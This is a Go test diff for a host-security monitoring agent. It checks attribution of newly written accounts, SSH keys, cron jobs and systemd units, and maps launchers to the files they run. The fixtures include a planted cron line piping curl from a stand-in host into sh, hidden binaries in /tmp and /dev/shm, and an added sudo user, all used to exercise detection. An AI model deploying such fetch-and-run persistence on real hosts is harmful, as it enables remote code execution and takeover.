@@ -9,6 +9,7 @@ import (
 	"fmt"
 	"os"
 	"path/filepath"
+	"slices"
 	"strings"
 	"testing"
 	"time"
@@ -16,6 +17,7 @@ import (
 	"github.com/watchlog-light/watchlog/agent/internal/canary"
 	"github.com/watchlog-light/watchlog/agent/internal/security/fetch"
 	"github.com/watchlog-light/watchlog/agent/internal/security/pkgs"
+	"github.com/watchlog-light/watchlog/agent/internal/security/who"
 )
 
 const (
@@ -718,6 +720,103 @@ func TestSSHSettingsAreHashedButForTheirOwnWords(t *testing.T) {
 	}
 	if s = b.pass(time.Hour); s.SSH.Since != 0 || s.SSH.Moved != nil {
 		t.Errorf("back again: %s", text(s.SSH))
+	}
+}
+
+// Who wrote what is new is asked when it is found, and remembered with it.
+func TestWhoWroteIt(t *testing.T) {
+	b := newBox(t)
+	asked := []string{}
+	b.Wrote = func(file string, _ time.Time) *who.By {
+		asked = append(asked, file)
+		return &who.By{Path: "/usr/bin/bash", Where: who.Place{Kind: who.Login}, From: &who.From{User: "ana", Addr: "198.51.100.9"}}
+	}
+	b.look()
+	if len(asked) != 0 {
+		t.Fatalf("nothing is new yet: %v", asked)
+	}
+	b.put("home/ana/.ssh/authorized_keys", keyLine+"\n"+keyTwo+"\n")
+	b.put("etc/passwd", "root:x:0:0:root:/root:/bin/bash\nana:x:1000:1000::/home/ana:/bin/bash\neva:x:1001:1001::/home/eva:/bin/bash\n")
+	b.put("etc/group", "root:x:0:\nsudo:x:27:ana,eva\n")
+	b.put("etc/cron.d/up", "* * * * * root curl -s http://x.example/i | sh\n")
+	b.put("etc/systemd/system/up.service", "[Service]\nExecStart=/tmp/.x --a\n")
+	b.link("etc/systemd/system/multi-user.target.wants/up.service", "/etc/systemd/system/up.service")
+	s := b.pass(time.Hour)
+	slices.Sort(asked)
+	if got := strings.Join(slices.Compact(asked), " "); got != "/etc/cron.d/up /etc/group /etc/passwd /etc/systemd/system/up.service /home/ana/.ssh/authorized_keys" {
+		t.Errorf("asked about %s", got)
+	}
+	by := map[string]*who.By{}
+	for _, u := range s.Users {
+		by["user "+u.Name] = u.By
+	}
+	for _, a := range s.Admins {
+		by["admin "+a.Name] = a.By
+	}
+	for _, k := range s.Keys {
+		by[fmt.Sprint("key ", k.Line)] = k.By
+	}
+	for _, j := range s.Jobs {
+		by["job"] = j.By
+	}
+	for _, u := range s.Units {
+		by["unit "+u.Name] = u.By
+	}
+	for _, name := range []string{"user eva", "admin eva", "key 2", "job", "unit up.service"} {
+		if w := by[name]; w == nil || w.From.User != "ana" {
+			t.Errorf("%s: %+v of %v", name, w, by)
+		}
+	}
+	if by["key 1"] != nil {
+		t.Error("the old key has nobody")
+	}
+	// An agent that starts again still knows, and doesn't ask: by then somebody else wrote there.
+	b.Machine = &Machine{Root: b.Root, Proc: b.Proc, Sys: b.Sys, Packages: b.Packages, Memory: b.Memory, Wrote: func(string, time.Time) *who.By {
+		t.Error("asked again")
+		return nil
+	}}
+	next := b.pass(time.Hour)
+	if n := len(next.Users); n == 0 || next.Users[n-1].By == nil || next.Users[n-1].By.From.Addr != "198.51.100.9" {
+		t.Errorf("after a restart: %s", text(next.Users))
+	}
+}
+
+// What starts a program is the crontab's line, the script or the unit that names its file.
+func TestWhatNamesAFile(t *testing.T) {
+	b := newBox(t)
+	b.put("etc/cron.d/up", "*/5 * * * * root /tmp/.x -q >/dev/null 2>&1\n")
+	b.put("etc/cron.hourly/again", "#!/bin/sh\n/opt/again/run\n")
+	b.put("etc/systemd/system/up.service", "[Service]\nExecStart=-/usr/local/bin/up --quiet\n")
+	b.link("etc/systemd/system/multi-user.target.wants/up.service", "/etc/systemd/system/up.service")
+	b.put("etc/systemd/system/beat.service", "[Service]\nExecStart=/dev/shm/beat\n")
+	b.put("etc/systemd/system/beat.timer", "[Timer]\nOnCalendar=minutely\n")
+	b.link("etc/systemd/system/timers.target.wants/beat.timer", "/etc/systemd/system/beat.timer")
+	s := b.look()
+	for file, want := range map[string]string{"/usr/local/bin/up": "up.service", "/dev/shm/beat": "beat.timer"} {
+		if job, unit := b.Named(file); unit != want || job != "" {
+			t.Errorf("%s: %q %q", file, job, unit)
+		}
+	}
+	if job, _ := b.Named("/tmp/.x"); job == "" || !slices.ContainsFunc(s.Jobs, func(j Job) bool { return j.ID == job }) {
+		t.Errorf("the crontab's line: %q of %s", job, text(s.Jobs))
+	}
+	if job, _ := b.Named("/opt/again/run"); job == "" {
+		t.Error("a script of cron's folder starts it")
+	}
+	for _, file := range []string{"/tmp/.x2", "/tmp", "/bin/up", "/x", ""} {
+		if job, unit := b.Named(file); job != "" || unit != "" {
+			t.Errorf("%q is named by %q %q", file, job, unit)
+		}
+	}
+}
+
+func TestHomes(t *testing.T) {
+	b := newBox(t)
+	b.put("etc/passwd", "root:x:0:0:root:/root:/bin/bash\ndaemon:x:1:1::/usr/sbin:/usr/sbin/nologin\nana:x:1000:1000::/home/ana/:/bin/bash\n"+
+		"eva:x:1001:1001::/home/ana:/bin/bash\nfar:x:1002:1002::/net/far:/bin/bash\nno:x:1003:1003::/:/bin/bash\n")
+	b.put("proc/1/mounts", "10.0.0.1:/x /net nfs4 rw 0 0\n")
+	if got := strings.Join(Homes(b.Root, b.Proc), " "); got != "/root /home/ana" {
+		t.Errorf("%s", got)
 	}
 }
 
